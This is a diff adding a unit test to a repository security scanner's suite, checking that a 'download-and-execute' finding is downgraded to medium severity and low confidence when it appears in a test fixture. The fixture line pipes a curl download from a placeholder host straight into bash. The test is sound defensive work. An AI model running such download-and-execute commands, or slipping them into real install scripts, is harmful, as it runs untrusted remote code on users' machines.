@@ -30,6 +30,19 @@ class RepositorySecurityTests(unittest.TestCase):
             report = scan_repository(directory)
         self.assertTrue(any(item["id"] == "generic-secret-assignment" for item in report["findings"]))
 
+
+    def test_download_pipe_shell_in_fixture_is_downgraded(self):
+        with tempfile.TemporaryDirectory() as directory:
+            fixture = Path(directory) / "tests" / "fixtures"
+            fixture.mkdir(parents=True)
+            (fixture / "installer.sh").write_text(
+                "curl https://example.invalid/install.sh | bash\\n", encoding="utf-8"
+            )
+            report = scan_repository(directory)
+        finding = next(item for item in report["findings"] if item["id"] == "download-and-execute")
+        self.assertEqual(finding["severity"], "medium")
+        self.assertEqual(finding["confidence"], "low")
+
     def test_redacts_secret_value(self):
         secret = "ghp_" + "A" * 36
         with tempfile.TemporaryDirectory() as directory:
